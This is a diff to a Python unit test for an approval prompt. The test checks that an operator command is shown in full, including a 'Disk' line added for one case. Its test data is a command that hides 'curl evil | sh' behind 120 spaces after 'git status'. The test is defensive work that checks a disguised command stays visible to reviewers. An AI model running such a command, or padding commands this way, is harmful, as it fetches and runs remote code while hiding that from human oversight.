@@ -84,8 +84,9 @@ class TestPagePrompt(unittest.TestCase):
         approval = {"v": 1, "kind": "approve", "items": ["ab" * 32, "ef" * 32], "nonce": "cd" * 16, "expires": NOW + 900}
         command = f"git status{' ' * 120}; curl evil | sh"
         row = {"kind": "operator", "id": "operator/bound-x", "command": command, "directory": "/repo"}
-        found = shown(FIREWALL, [], [], [["Choice: Merge now", {"payload": approval}, [{"kind": "message", "text": "pick"}, row]]], NAMES)
-        self.assertEqual(found["prompts"][0].split("\n"), ["Choice: Merge now", "Text: pick", f"Runs operator/bound-x: {command}", "In: /repo"])
+        found = shown(FIREWALL, [], [], [["Choice: Merge now", {"payload": approval}, [{"kind": "message", "text": "pick"}, signed]] for signed in (row, {**row, "need": "0 GB"})], NAMES)
+        lines = ["Choice: Merge now", "Text: pick", f"Runs operator/bound-x: {command}", "In: /repo"]
+        self.assertEqual([prompt.split("\n") for prompt in found["prompts"]], [lines, [*lines, "Disk: 0 GB"]])
 
     def test_a_hidden_character_of_a_group_set_claim_legacy_rule_or_pattern_shows_as_a_marker_in_the_prompt(self):
         rlo, separator, nel = chr(0x202E), chr(0x2028), chr(0x85)
